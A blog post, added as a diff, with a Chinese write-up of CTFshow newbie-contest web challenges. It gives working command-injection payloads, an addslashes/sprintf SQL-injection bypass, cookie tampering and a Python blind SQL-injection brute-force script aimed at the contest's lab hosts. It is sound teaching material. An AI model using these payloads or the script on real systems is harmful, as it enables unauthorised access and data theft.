@@ -1,0 +1,58 @@
+{
+  "title": "CTFshow萌新赛",
+  "date": "2025-03-03T23:05:23+08:00",
+  "lastmod": "2025-05-07T23:44:09+08:00",
+  "draft": false,
+  "url": "/2025/03/03/ctfshow萌新赛/",
+  "wordpress_id": 338,
+  "wordpress_source": "https://sun1028.top/2025/03/03/ctfshow%e8%90%8c%e6%96%b0%e8%b5%9b/",
+  "description": "Web 签到 <?php if(isset($_GET[‘url’])){      […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">Web</h2>
+<h3 class="wp-block-heading">签到</h3>
+<pre class="wp-block-preformatted">&lt;?php <br/>if(isset($_GET['url'])){<br/>        system("curl https://".$_GET['url'].".ctf.show");<br/>}else{<br/>        show_source(__FILE__);<br/>}<br/> ?&gt;</pre>
+<p class="wp-block-paragraph">进去就是源码</p>
+<p class="wp-block-paragraph">考察命令执行</p>
+<pre class="wp-block-preformatted">?url=;ls;<br/>?url=;cat flag;<br/>用||也一样可以</pre>
+<h3 class="wp-block-heading">给她</h3>
+<p class="wp-block-paragraph">dirsearch扫一下，发现存在git文件</p>
+<p class="wp-block-paragraph">用GitHack扫一下，获得源码</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$pass=sprintf("and pass='%s'",addslashes($_GET['pass']));<br/>$sql=sprintf("select * from user where name='%s' $pass",addslashes($_GET['name']));<br/>?&gt;</pre>
+<p class="wp-block-paragraph">sql限制，利用的原理是<code>%1$\</code>为空，所以我们构造<code>%1$'</code>单引号前的转义符会被置空（函数有漏洞）</p>
+<pre class="wp-block-preformatted">?name=admin&amp;pass=%1$' or 1=1--+</pre>
+<p class="wp-block-paragraph">404了，但是提示了</p>
+<pre class="wp-block-preformatted">flag in /flag</pre>
+<p class="wp-block-paragraph">多了cookie，感觉像加密，解密后发现是flag.txt（hex）</p>
+<p class="wp-block-paragraph">感觉脑洞了，说flag在/flag下</p>
+<p class="wp-block-paragraph">那就对flag进行编码，然后替换它的cookie</p>
+<p class="wp-block-paragraph">成功得到flag</p>
+<h3 class="wp-block-heading">假赛生</h3>
+<p class="wp-block-paragraph">提示：register.php login.php 大佬们别扫了</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>session_start();<br/>include('config.php');<br/>if(empty($_SESSION['name'])){<br/>    show_source("index.php");<br/>}else{<br/>    $name=$_SESSION['name'];<br/>    $sql='select pass from user where name="'.$name.'"';<br/>    echo $sql."&lt;br /&gt;";<br/>    system('4rfvbgt56yhn.sh');<br/>    $query=mysqli_query($conn,$sql);<br/>    $result=mysqli_fetch_assoc($query);<br/>    if($name==='admin'){<br/>        echo "admin!!!!!"."&lt;br /&gt;";<br/>        if(isset($_GET['c'])){<br/>            preg_replace_callback("/\w\W*/",function(){die("not allowed!");},$_GET['c'],1);<br/>            echo $flag;<br/>        }else{<br/>            echo "you not admin";<br/>        }<br/>    }<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">审一下，就是要以admin身份呗，然后传参</p>
+<p class="wp-block-paragraph">但是直接注册admin不允许，这边用admin+空格绕过</p>
+<pre class="wp-block-preformatted">[\s]表示，只要出现空白就匹配<br/>[\S]表示，非空白就匹配<br/>\w 匹配包括下划线的任何单词字符。等价于“[A-Za-z0-9_]"<br/>\W 匹配任何非单词字符。等价于“[^A-Za-z0-9_]"</pre>
+<p class="wp-block-paragraph">c不知道传啥，结果啥都不传，得到flag，居然还可以这样</p>
+<h3 class="wp-block-heading">萌新记忆</h3>
+<p class="wp-block-paragraph">dirsearch扫一下，出现了登陆页</p>
+<p class="wp-block-paragraph">这边用户名直接试试了admin，密码随便，回显密码错误</p>
+<p class="wp-block-paragraph">说明用户名就是admin</p>
+<p class="wp-block-paragraph">fuzz一下，发现过滤了or，可以用||替代，注释符号也被过滤了</p>
+<p class="wp-block-paragraph">对密码进行爆破</p>
+<pre class="wp-block-preformatted">import requests<br/>url="http://4d08b415-e79f-4eb8-84dd-db10d57f5e8a.challenge.ctf.show/admin/checklogin.php"<br/>letter="0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ"<br/>flag=""<br/>for i in range(1,20):<br/>    for j in letter:<br/>        payload=f"'||substr(p,{i},1)&lt;'{j}"<br/>        data={<br/>            'u':payload,<br/>            'p':1<br/>            }<br/>        res=requests.post(url=url,data=data).text<br/>        print(res)<br/>        if "密码错误" == res:<br/>            flag += chr(ord(j)-1)<br/>            print(flag)<br/>            break<br/>            <br/>-------------执行结果--------------<br/>cptbtptpbcptdtptp//</pre>
+<p class="wp-block-paragraph">说明密码是17位</p>
+<p class="wp-block-paragraph">解释一下脚本的payload：</p>
+<pre class="wp-block-preformatted">payload="'||substr(p,{},1)&lt;'{}".format(i,j)<br/>data={<br/>            'u':payload,<br/>            'p':1<br/>            }</pre>
+<p class="wp-block-paragraph">这个对u参数传入我们的payload，然后p参数随便输入的</p>
+<p class="wp-block-paragraph">其中<code>'</code>是为了闭合u参数的（用于闭合原 SQL 语句中 <code>username</code> 部分的单引号，破坏原有的查询结构），</p>
+<pre class="wp-block-preformatted">SELECT * FROM users WHERE username = '输入的用户名' AND password = '输入的密码';<br/>//这么展示一下应该就清晰明了了吧</pre>
+<p class="wp-block-paragraph">也就是使得我们后面的爆破语句，可以实现对p参数的爆破，从而达到效果</p>
+<p class="wp-block-paragraph">脚本还是很简单的</p>
+<h3 class="wp-block-heading">数学及格了</h3>
+<p class="wp-block-paragraph">进入不去网址，后面才知道是因为靶机炸了</p>
+
